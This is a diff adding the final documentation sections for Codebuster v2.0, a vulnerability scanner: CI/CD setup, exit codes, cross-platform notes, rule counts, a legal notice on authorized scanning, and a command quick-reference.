+      codebuster ./src -oS results.sarif --fail-on high
+
+  - name: Upload SARIF
+    uses: github/codeql-action/upload-sarif@v2
+    with:
+      sarif_file: results.sarif
+
+GitLab CI:
+
+  security_scan:
+    script:
+      - pip install .
+      - codebuster ./src -oJ report.json --fail-on critical
+
+Exit codes:
+  0 = scan complete, no findings above --fail-on threshold
+  1 = findings found at or above --fail-on severity
+
+================================================================================
+SECTION 14 — CROSS-PLATFORM SUPPORT
+================================================================================
+
+Windows:
+  Colors enabled via ctypes SetConsoleMode (Windows 10+).
+  Falls back to colorama if available.
+  Falls back to no-color if terminal lacks ANSI support.
+  All file paths use pathlib.Path (correct backslash handling).
+  Multiprocessing uses "spawn" context for Windows compatibility.
+  pip install creates codebuster in Python Scripts directory.
+
+Linux / macOS:
+  Full ANSI color support.
+  pip install creates codebuster in ~/.local/bin or /usr/local/bin.
+  Also works as: python -m codebuster or ./codebuster/cli.py.
+
+Color control:
+  --no-color flag or NO_COLOR environment variable disables colors.
+  Dumb terminals auto-detected and colors disabled.
+
+Unicode handling:
+  UTF-8 encoding with errors='ignore' for file reading.
+  Fallback to ASCII block characters for bar charts on limited terminals.
+
+================================================================================
+SECTION 15 — CURRENT COUNTS (VERIFIED)
+================================================================================
+
+  Module      | Built-in Count | Storage
+  ------------|----------------|----------------------------------
+  SAST Rules  | 277            | Python + rules/sast/*.yaml
+  Secrets     | 124 patterns   | Python + rules/secrets/all.yaml
+  SCA CVEs    | 16 entries     | Python embedded VULN_DB
+  DAST Checks | 6 passive + 35 active + 25 Nikto paths | YAML packs
+  Nuclei      | 25 templates   | Python + rules/nuclei/all.yaml
+
+  Languages supported: 16
+    Python, JavaScript, TypeScript, Java, Go, PHP, Ruby,
+    C, C++, C#, Rust, Kotlin, Swift, Shell, YAML, Terraform
+
+  Manifest parsers: 13 formats across 7 ecosystems
+  Report formats: 4 (HTML, JSON, SARIF, Markdown)
+  Deep scanners: 11 language-specific modules
+
+================================================================================
+SECTION 16 — LEGAL NOTICE
+================================================================================
+
+SAST, Secrets, and SCA modules only read local files — always safe to run.
+
+DAST and Nuclei modules make real HTTP requests to target systems.
+Only scan systems you own or have explicit written permission to test.
+Unauthorized scanning may violate computer misuse laws in your
+jurisdiction.
+
+================================================================================
+SECTION 17 — QUICK REFERENCE CARD
+================================================================================
+
+  COMMAND                                WHAT IT DOES
+  -------                                ------------
+  codebuster app.py                      Scan a file (auto)
+  codebuster ./project                   Scan a directory (auto)
+  codebuster http://localhost            Web scan (auto)
+  codebuster ./src http://localhost      Full scan (all 5 modules)
+  codebuster -sS ./src                   SAST only
+  codebuster -sC ./src                   Secrets only
+  codebuster -sD .                       CVE dependency scan only
+  codebuster -sW http://t                Web/DAST only
+  codebuster -sN http://t                Nuclei only
+  codebuster -A ./src                    Aggressive (all + verbose)
+  codebuster -T4 http://t                Fast timing
+  codebuster -sN --script vuln http://t  CVE templates
+  codebuster ./src -oH report.html       HTML report
+  codebuster ./src -oS out.sarif         SARIF report
+  codebuster ./src -oA scan              All formats at once
+  codebuster ./src --fail-on critical    CI/CD gate
+  codebuster ./src --custom-rules rules  Load YAML rule packs
+  codebuster ./src --deep                Deep taint analysis
+  codebuster --help                      Full help
+  codebuster --version                   Version info
+  codebuster --list-rules                All built-in rules
+  codebuster --list-scripts              Nuclei categories
+
+================================================================================
+               Codebuster v2.0 — 100% Offline — YAML-Driven Rules
+         SAST(277) . Secrets(124) . SCA(16 CVEs) . DAST . Nuclei(25)
+================================================================================
